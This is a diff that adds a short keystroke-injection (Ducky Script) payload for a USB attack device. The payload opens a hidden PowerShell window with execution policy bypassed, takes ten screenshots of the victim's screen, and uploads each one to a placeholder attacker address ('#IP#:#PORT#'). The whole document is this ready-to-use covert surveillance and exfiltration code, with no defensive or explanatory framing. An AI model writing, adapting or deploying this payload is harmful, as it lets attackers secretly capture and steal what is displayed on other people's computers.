@@ -1,0 +1,13 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
+STRING  System.Windows.Forms|Out-Null;for($i=1;$i -le
+STRING  10;$i++){$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object Drawing.Bitmap
+STRING  $b.Width,$b.Height;$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen($b.Location,[Drawi
+STRING ng.Point]::Empty,$b.Size);$f=$env:TEMP+'\s'+$i+'.png';$bmp.Save($f);$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$f)|Out-Null;$bmp.Dispose();$g.Disp
+STRING ose();Start-Sleep
+STRING  5}"
+ENTER
